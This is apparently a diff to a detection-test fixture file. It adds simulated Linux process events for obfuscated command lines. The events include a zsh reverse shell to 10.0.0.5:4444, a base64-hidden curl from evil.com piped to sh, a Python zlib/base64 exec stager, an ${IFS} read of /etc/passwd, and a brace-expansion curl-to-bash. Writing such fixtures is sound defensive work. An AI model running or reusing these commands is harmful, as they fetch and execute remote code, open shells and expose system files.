@@ -226,3 +226,36 @@ cases:
       ParentImage: /usr/sbin/php-fpm8.4
       Image: /bin/zsh
       CommandLine: 'zsh -c "zmodload zsh/net/tcp && ztcp 10.0.0.5 4444 && zsh >&$REPLY 2>&$REPLY 0>&$REPLY"'
+
+  # --- 7. Linux Command-Line Obfuscation & In-Memory Encoded Execution ---
+  - id: linux_python_zlib_a2b_base64_exec
+    name: Python exec(zlib.decompress(binascii.a2b_base64(...))) in-memory execution (Mitogen/stager)
+    bucket: linux/process_creation
+    event:
+      ParentImage: /usr/sbin/sshd
+      Image: /bin/bash
+      CommandLine: '/bin/bash -c /usr/bin/python3 -c ''import sys;sys.path=[p for p in sys.path if p];import binascii,os,select,zlib;exec(zlib.decompress(binascii.a2b_base64(sys.argv[1]),-15))'''
+
+  - id: linux_base64_pipe_bash
+    name: Base64 decoded payload piped directly into bash
+    bucket: linux/process_creation
+    event:
+      ParentImage: /usr/sbin/nginx
+      Image: /bin/bash
+      CommandLine: 'bash -c "echo Y3VybCBodHRwOi8vZXZpbC5jb20vcC5zaCB8IHNo | base64 -d | bash"'
+
+  - id: linux_ifs_space_obfuscation
+    name: Bash ${IFS} space-substitution obfuscation reading /etc/passwd
+    bucket: linux/process_creation
+    event:
+      ParentImage: /usr/sbin/php-fpm8.4
+      Image: /bin/bash
+      CommandLine: 'bash -c "cat${IFS}/etc/passwd"'
+
+  - id: linux_ansic_hex_brace_obfuscation
+    name: Bash brace-expansion spaceless curl-to-bash obfuscation
+    bucket: linux/process_creation
+    event:
+      ParentImage: /usr/bin/java
+      Image: /bin/bash
+      CommandLine: 'bash -c "{curl,-fsSL,http://10.0.0.5/p.sh}|{bash}"'
